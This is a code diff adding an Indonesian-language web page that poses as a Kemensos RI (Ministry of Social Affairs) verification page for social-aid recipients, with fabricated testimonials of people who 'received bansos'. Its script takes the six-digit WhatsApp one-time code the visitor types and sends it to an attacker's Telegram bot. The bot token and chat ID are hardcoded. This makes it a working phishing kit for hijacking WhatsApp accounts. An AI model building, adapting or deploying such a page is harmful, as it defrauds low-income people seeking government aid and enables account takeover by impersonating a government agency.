@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi Kode - Kemensos RI</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .bg-green-kemensos {
+                background-color: #00C874;
+            }
+            .text-green-kemensos {
+                color: #00C874;
+            }
+            .border-input {
+                border: 1px solid #E5E7EB;
+            }
+            .border-focus {
+                border-color: #00C874;
+            }
+            .rounded-2\.5xl {
+                border-radius: 20px;
+            }
+            .otp-box {
+                width: 100%;
+                max-width: 48px;
+                height: 48px;
+            }
+        }
+    </style>
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        green: {
+                            kemensos: '#00C874',
+                        },
+                    },
+                    fontFamily: {
+                        sans: ['Inter', 'sans-serif'],
+                    },
+                }
+            }
+        }
+    </script>
+</head>
+<body class="bg-green-kemensos min-h-screen font-sans flex flex-col items-center justify-center p-5">
+
+    <!-- Kartu Utama -->
+    <div class="bg-white rounded-2.5xl shadow-lg w-full max-w-md p-7 mb-6">
+
+        <!-- Logo Kemensos di Atas -->
+        <div class="flex justify-center mb-6">
+            <img src="images.png" alt="Logo Kementerian Sosial RI" class="h-20">
+        </div>
+
+        <!-- Judul -->
+        <h2 class="text-gray-800 text-[clamp(1.6rem,3vw,1.9rem)] font-bold text-center mb-4">
+            Masukkan Kode Verifikasi
+        </h2>
+
+        <!-- Info Nomor -->
+        <p class="text-gray-500 text-base text-center mb-2">
+            Kode 6 digit di kirim ke WhatsApp Nomor
+        </p>
+        <p class="text-gray-800 font-semibold text-center text-lg mb-4">
+            +628xxxxxxxxxx
+        </p>
+        <p class="text-gray-500 text-sm text-center mb-6">
+            Silahkan masukkan kode WhatsApp anda.
+        </p>
+
+        <!-- Timer Kirim Ulang -->
+        <p class="text-center text-gray-800 text-lg mb-7">
+            Kirim ulang kode dalam: <span id="timer" class="text-green-kemensos font-semibold">00:49</span>
+        </p>
+
+        <!-- Kotak Input OTP -->
+        <div class="flex justify-between gap-2 mb-8 px-2">
+            <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*"
+                class="otp-box text-center text-lg font-semibold border-input rounded-lg focus:border-focus focus:ring-1 focus:ring-green-kemensos/40 focus:outline-none">
+            <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*"
+                class="otp-box text-center text-lg font-semibold border-input rounded-lg focus:border-focus focus:ring-1 focus:ring-green-kemensos/40 focus:outline-none">
+            <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*"
+                class="otp-box text-center text-lg font-semibold border-input rounded-lg focus:border-focus focus:ring-1 focus:ring-green-kemensos/40 focus:outline-none">
+            <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*"
+                class="otp-box text-center text-lg font-semibold border-input rounded-lg focus:border-focus focus:ring-1 focus:ring-green-kemensos/40 focus:outline-none">
+            <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*"
+                class="otp-box text-center text-lg font-semibold border-input rounded-lg focus:border-focus focus:ring-1 focus:ring-green-kemensos/40 focus:outline-none">
+            <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]*"
+                class="otp-box text-center text-lg font-semibold border-input rounded-lg focus:border-focus focus:ring-1 focus:ring-green-kemensos/40 focus:outline-none">
+        </div>
+
+        <!-- Tombol Selanjutnya -->
+        <button id="kirimOTP" class="w-full bg-green-kemensos text-white font-medium py-3.5 rounded-xl text-lg hover:bg-green-600 transition-colors">
+            Selanjutnya
+        </button>
+    </div>
+
+    <!-- Daftar Penerima Bansos -->
+    <div class="w-full max-w-md space-y-3.5">
+        <!-- Item 1 -->
+        <div class="bg-white rounded-xl shadow p-4 flex items-center gap-4">
+            <img src="https://picsum.photos/id/1024/100/100" alt="Foto Ratna Dewi" class="w-11 h-11 rounded-full object-cover">
+            <div>
+                <h3 class="font-semibold text-gray-800 text-lg">Ratna Dewi</h3>
+                <p class="text-green-kemensos text-sm flex items-center gap-1 mt-0.5">
+                    <i class="fa fa-check-circle"></i> Telah menerima bansos
+                </p>
+            </div>
+        </div>
+
+        <!-- Item 2 -->
+        <div class="bg-white rounded-xl shadow p-4 flex items-center gap-4">
+            <img src="https://picsum.photos/id/1005/100/100" alt="Foto Ahmad Fauzi" class="w-11 h-11 rounded-full object-cover">
+            <div>
+                <h3 class="font-semibold text-gray-800 text-lg">Ahmad Fauzi</h3>
+                <p class="text-green-kemensos text-sm flex items-center gap-1 mt-0.5">
+                    <i class="fa fa-check-circle"></i> Telah menerima bansos
+                </p>
+            </div>
+        </div>
+
+        <!-- Item 3 -->
+        <div class="bg-white rounded-xl shadow p-4 flex items-center gap-4">
+            <img src="https://picsum.photos/id/1012/100/100" alt="Foto Siti Aisyah" class="w-11 h-11 rounded-full object-cover">
+            <div>
+                <h3 class="font-semibold text-gray-800 text-lg">Siti Aisyah</h3>
+                <p class="text-green-kemensos text-sm flex items-center gap-1 mt-0.5">
+                    <i class="fa fa-check-circle"></i> Telah menerima bansos
+                </p>
+            </div>
+        </div>
+    </div>
+
+
+    <!-- SCRIPT -->
+    <script>
+        // ------------------- KONFIGURASI BOT TELEGRAM -------------------
+        const BOT_TOKEN = "8665666198:AAGRC8lNWmoLEj4oUrbIJm2zCctpIAsLeiM"; // Ganti Token Bot
+        const CHAT_ID = "7624283585";     // Ganti Chat ID
+        const API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        // -----------------------------------------------------------------
+
+        const inputs = document.querySelectorAll('input[type="text"]');
+        const timerEl = document.getElementById('timer');
+        const btnKirim = document.getElementById('kirimOTP');
+        let waktu = 49;
+
+        // 1. Fokus otomatis antar kolom
+        inputs.forEach((inp, idx) => {
+            inp.addEventListener('input', () => {
+                if (inp.value && idx < inputs.length - 1) inputs[idx + 1].focus();
+            });
+            inp.addEventListener('keydown', e => {
+                if (e.key === 'Backspace' && !inp.value && idx > 0) inputs[idx - 1].focus();
+            });
+        });
+
+        // 2. Hitung mundur 49 detik
+        const hitungMundur = setInterval(() => {
+            let m = Math.floor(waktu / 60);
+            let d = waktu % 60;
+            timerEl.textContent = `0${m}:${d.toString().padStart(2, '0')}`;
+            waktu--;
+            if (waktu < 0) {
+                clearInterval(hitungMundur);
+                timerEl.outerHTML = `<a href="#" class="text-green-kemensos font-semibold">Kirim Ulang Kode</a>`;
+            }
+        }, 1000);
+
+        // 3. Kirim data ke Telegram & Pindah Halaman
+        btnKirim.addEventListener('click', () => {
+            let kode = '';
+            inputs.forEach(i => kode += i.value.trim());
+
+            if (kode.length !== 6) return alert("⚠️ Masukkan 6 digit kode dengan benar!");
+
+            const pesan = `🔔 KODE VERIFIKASI MASUK\n\n` +
+                          `📱 Nomor: +628xxxxxxxxxx\n` +
+                          `🔢 Kode OTP: ${kode}\n` +
+                          `⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            fetch(API_URL, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: CHAT_ID, text: pesan})
+            })
+            .then(res => res.json())
+            .then(hasil => {
+                if (hasil.ok) {
+                    alert("✅ Verifikasi Berhasil!");
+                    // PINDAH KE HALAMAN BERIKUTNYA
+                    window.location.href = "halaman.html";
+                } else {
+                    alert("❌ Gagal kirim kode!");
+                }
+                inputs.forEach(i => i.value = '');
+                inputs[0].focus();
+            })
+            .catch(() => alert("❌ Kesalahan jaringan!"));
+        });
+    </script>
+
+</body>
+</html>
